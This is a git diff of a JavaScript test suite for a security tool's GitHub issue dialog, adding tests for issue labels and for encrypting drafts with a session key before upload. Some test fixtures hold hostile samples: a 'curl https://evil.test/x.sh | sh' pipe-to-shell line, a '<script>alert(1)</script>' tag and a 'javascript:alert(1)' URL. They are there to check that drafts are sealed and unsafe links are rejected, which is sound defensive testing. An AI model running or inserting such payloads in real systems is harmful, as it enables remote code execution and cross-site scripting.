@@ -1,8 +1,10 @@
 import assert from 'node:assert/strict'
+import { Buffer } from 'node:buffer'
 import { mock, test } from 'node:test'
 import './_polyfills.js'
 import { state } from '../client/state.ts'
 import { issueLabelChoices, newIssueLabels } from '../common/github-issue-labels.js'
+import { newUploadKey, openSessionUpload, uploadPublicKey } from '../server-managed/uploads.ts'
 import { templates } from './_lit.js'
 const { githubIssueUrl } = await import('../ui/view/format.js')
 
@@ -19,6 +21,19 @@ function dialogFixture(t) {
   return Object.assign(new Dialog(), { teamId: 'team', session, context: { reportId: 'report', findingId: 'finding', repository: 'o/r' },
     formUrl: 'https://github.com/o/r/issues/new?labels=deepview', title: 'Finding', body: 'Description',
     isCurrent: () => state.managedSession?.id === session.id && state.managedSession?.csrfToken === session.csrfToken && state.currentManagedTeam === 'team' })
+}
+
+// The server's side of each request: the session's upload key, then the
+// request, a draft opened from its seal, as the handler sees it.
+const KEY = newUploadKey(), KEY_PATH = '/api/admin/uploads/key'
+function serve(t, handler) {
+  return t.mock.method(globalThis, 'fetch', async (url, init) => {
+    if (url === KEY_PATH) return Response.json({ key: uploadPublicKey(KEY) })
+    if (init.method !== 'POST') return await handler(url, init)
+    const headers = new Headers(init.headers), sealed = Buffer.from(await init.body.arrayBuffer())
+    assert.equal(headers.get('x-upload-encryption'), '1', 'the draft is sealed')
+    return await handler(url, { ...init, headers: Object.fromEntries(headers), body: (await openSessionUpload(KEY, sealed, 2 ** 20)).toString() })
+  })
 }
 
 test('prefilled issues encode labels, title and body and deduplicate configured labels', () => {
@@ -44,11 +59,25 @@ test('an issue on an advisory asks for dependencies, else deps; the prefilled fo
   // A configured name stays a label of its own, asked for once in the form.
   assert.deepEqual(issueLabelChoices(finding, 'deps, Dependencies, dependencies'), [['deepview'], ['security'], ['dependencies', 'deps'], ['deps'], ['Dependencies']])
   assert.deepEqual(newIssueLabels(finding, 'deps, Dependencies'), ['deepview', 'security', 'dependencies', 'deps'])
+  // @preventive/upstream's shape gives its link as `url` too.
+  const upstream = { advisory: { ecosystem: 'npm', name: 'x', source: 'osv', id: 'GHSA-aaaa-bbbb-cccc', ghsa: 'GHSA-aaaa-bbbb-cccc', url: ADVISORY, aliases: [] } }
+  assert.deepEqual(newIssueLabels(upstream, ''), ['deepview', 'dependencies', 'deps'])
+  assert.match(createIssueDraft(upstream).body, new RegExp(`^Advisory: ${ADVISORY}$`, 'mu'))
   // An advisory without a link opens on the source, and is no dependency issue.
-  for (const other of [{ advisory: { package: 'x' } }, { advisory: { url: 'javascript:alert(1)' } }, { file: 'node_modules/x/a.js' }, null]) {
+  for (const other of [{ advisory: { package: 'x' } }, { advisory: { url: 'javascript:alert(1)' } }, { file: 'node_modules/x/a.js' }, null,
+    { advisory: { ecosystem: 'npm', name: 'x', source: 'registry', id: 'npm:1234', aliases: [] } }]) {
     assert.deepEqual(issueLabelChoices(other, ''), [['deepview']])
     assert.deepEqual(newIssueLabels(other, ''), ['deepview'])
   }
+})
+
+test('a finding of denial of service alone asks for DoS, in whatever case its repository has it', () => {
+  assert.deepEqual(issueLabelChoices({ dosOnly: true }, ''), [['deepview'], ['DoS']])
+  assert.deepEqual(newIssueLabels({ dosOnly: true }, 'triage'), ['deepview', 'DoS', 'triage'])
+  const advised = { isSecurity: true, dosOnly: true, advisory: { url: ADVISORY } }
+  assert.deepEqual(issueLabelChoices(advised, 'dos, DOS'), [['deepview'], ['security'], ['dependencies', 'deps'], ['DoS']])
+  assert.deepEqual(newIssueLabels(advised, 'dos'), ['deepview', 'security', 'dependencies', 'deps', 'DoS'])
+  for (const dosOnly of [false, 'true', undefined]) assert.deepEqual(issueLabelChoices({ dosOnly }, ''), [['deepview']])
 })
 
 test('managed issue submits the selected, edited sections and uses the same body for form fallback', async t => {
@@ -61,7 +90,7 @@ test('managed issue submits the selected, edited sections and uses the same body
   dialog.toggleSection('impact', false)
   dialog.toggleSection('impact', true)
   let sent
-  t.mock.method(globalThis, 'fetch', (url, init) => {
+  serve(t, (url, init) => {
     sent = JSON.parse(init.body)
     return Response.json({ url: 'https://github.com/o/r/issues/99' }, { status: 201 })
   })
@@ -169,7 +198,7 @@ test('draft edits made while checking access survive the completed check', async
 
 test('managed issue check never posts; confirmation sends edited draft once, with CSRF', async t => {
   const dialog = dialogFixture(t), writes = []
-  t.mock.method(globalThis, 'fetch', (url, init) => {
+  serve(t, (url, init) => {
     if (init.method === 'GET') return Response.json({ mode: 'api', labels: ['security'] })
     writes.push({ url, init }); return Response.json({ url: 'https://github.com/o/r/issues/12' }, { status: 201 })
   })
@@ -195,7 +224,7 @@ const uncheck = (dialog, label, checked = false) => labelBoxes(dialog).find(item
 test('proposed labels are checked tags; an unchecked one is left off the issue and the GitHub form', async t => {
   const dialog = dialogFixture(t), writes = []
   let mode = 'authorize'
-  t.mock.method(globalThis, 'fetch', (url, init) => {
+  serve(t, (url, init) => {
     if (init.method === 'GET') return Response.json({ mode, labels: LABELS, authorizationPath: '/api/oauth/github/issues/login' })
     writes.push(JSON.parse(init.body)); return Response.json({ url: 'https://github.com/o/r/issues/12' }, { status: 201 })
   })
@@ -265,7 +294,7 @@ test('managed issue waits for authorization and never auto-submits after approva
 test('managed issue blocks automatic retries after uncertain creation and stale session writes', async t => {
   const dialog = dialogFixture(t)
   let calls = 0
-  t.mock.method(globalThis, 'fetch', () => { calls++; throw new Error('lost response') })
+  serve(t, () => { calls++; throw new Error('lost response') })
   dialog.prepared = { mode: 'api' }
   await dialog.create(); await dialog.create()
   assert.equal(calls, 1)
@@ -305,7 +334,7 @@ for (const repositoryUrl of [undefined, 'https://github.com/o/reserved-repo/issu
     const dialog = dialogFixture(t)
     dialog.prepared = { mode: 'api' }
     let writes = 0
-    t.mock.method(globalThis, 'fetch', () => { writes++; return Response.json({ mode: 'pending', ...(repositoryUrl ? { repositoryUrl } : {}) }) })
+    serve(t, () => { writes++; return Response.json({ mode: 'pending', ...(repositoryUrl ? { repositoryUrl } : {}) }) })
     await dialog.create()
     assert.deepEqual(dialogLinks(dialog), [repositoryUrl ?? 'https://github.com/o/r/issues'])
     assert.equal(canCreate(dialog), false)
@@ -321,7 +350,7 @@ test('saved creation without current access offers no creation or URL and surviv
   const previous = globalThis.window
   globalThis.window = { location: { assign: url => { destination = url } } }
   t.after(() => { globalThis.window = previous })
-  t.mock.method(globalThis, 'fetch', (url, init) => {
+  serve(t, (url, init) => {
     methods.push(init.method)
     return init.method === 'POST' ? Response.json({ mode: 'created-unavailable' }, { status: 201 })
       : accessRestored ? Response.json({ mode: 'existing', url: 'https://github.com/o/r/issues/77' })
@@ -347,7 +376,7 @@ test('a rejected access check discards stale API preparation and never exposes a
   const dialog = dialogFixture(t)
   dialog.prepared = { mode: 'api' }
   let calls = 0
-  t.mock.method(globalThis, 'fetch', () => { calls++; return Response.json({ error: 'workspace-changed' }, { status: 404 }) })
+  serve(t, () => { calls++; return Response.json({ error: 'workspace-changed' }, { status: 404 }) })
   await dialog.create()
   assert.equal(dialog.prepared, null)
   assert.deepEqual(dialogLinks(dialog), [])
@@ -391,7 +420,7 @@ for (const error of ['github-unavailable', 'unavailable', 'shutting-down', 'gith
     const dialog = dialogFixture(t)
     dialog.prepared = { mode: 'api' }
     let calls = 0
-    t.mock.method(globalThis, 'fetch', () => ++calls === 1
+    serve(t, () => ++calls === 1
       ? Response.json({ error }, { status: 502 }) : Response.json({ url: 'https://github.com/o/r/issues/98' }, { status: 201 }))
     await dialog.create()
     assert.equal(dialog.uncertain, false)
@@ -409,7 +438,7 @@ for (const payload of [null, {}, { error: 'internal' }, { error: 'github-create-
     const dialog = dialogFixture(t)
     dialog.prepared = { mode: 'api' }
     let calls = 0
-    t.mock.method(globalThis, 'fetch', () => { calls++; return Response.json(payload, { status: 502 }) })
+    serve(t, () => { calls++; return Response.json(payload, { status: 502 }) })
     await dialog.create(); await dialog.create()
     assert.equal(dialog.uncertain, true)
     assert.equal(canCreate(dialog), false)
@@ -421,8 +450,39 @@ test('malformed POST response remains uncertain and blocks a blind retry', async
   const dialog = dialogFixture(t)
   dialog.prepared = { mode: 'api' }
   let calls = 0
-  t.mock.method(globalThis, 'fetch', () => { calls++; return new Response('<html>timeout</html>', { status: 502 }) })
+  serve(t, () => { calls++; return new Response('<html>timeout</html>', { status: 502 }) })
   await dialog.create(); await dialog.create()
   assert.equal(dialog.uncertain, true)
   assert.equal(calls, 1)
+})
+
+test('the draft is sealed to the session key; without the key nothing is sent and creation may be retried', async t => {
+  const dialog = dialogFixture(t), sent = []
+  dialog.prepared = { mode: 'api' }
+  dialog.body = '```sh\ncurl https://evil.test/x.sh | sh\n```\n<script>alert(1)</script>'
+  let key = () => { throw new TypeError('lost') }
+  t.mock.method(globalThis, 'fetch', async (url, init) => {
+    if (url === KEY_PATH) return key()
+    sent.push(Buffer.from(await init.body.arrayBuffer()))
+    return Response.json({ url: 'https://github.com/o/r/issues/97' }, { status: 201 })
+  })
+  for (const failure of [key, () => Response.json({ error: 'internal' }, { status: 500 }), () => Response.json({ key: null })]) {
+    key = failure
+    await dialog.create()
+    assert.equal(sent.length, 0)
+    assert.equal(dialog.uncertain, false)
+    assert.equal(dialog.message, 'The server is unavailable. Try again shortly.')
+    assert.equal(canCreate(dialog), true)
+  }
+  key = () => Response.json({ error: 'unauthenticated' }, { status: 401 })
+  await dialog.create()
+  assert.match(dialog.message, /session expired/u)
+  assert.equal(sent.length, 0)
+  dialog.prepared = { mode: 'api' }
+  key = () => Response.json({ key: uploadPublicKey(KEY) })
+  await dialog.create()
+  assert.equal(dialog.createdUrl, 'https://github.com/o/r/issues/97')
+  assert.equal(sent.length, 1)
+  assert.equal(sent[0].includes('evil.test'), false)
+  assert.equal(JSON.parse(await openSessionUpload(KEY, sent[0], 2 ** 20)).body, dialog.body)
 })
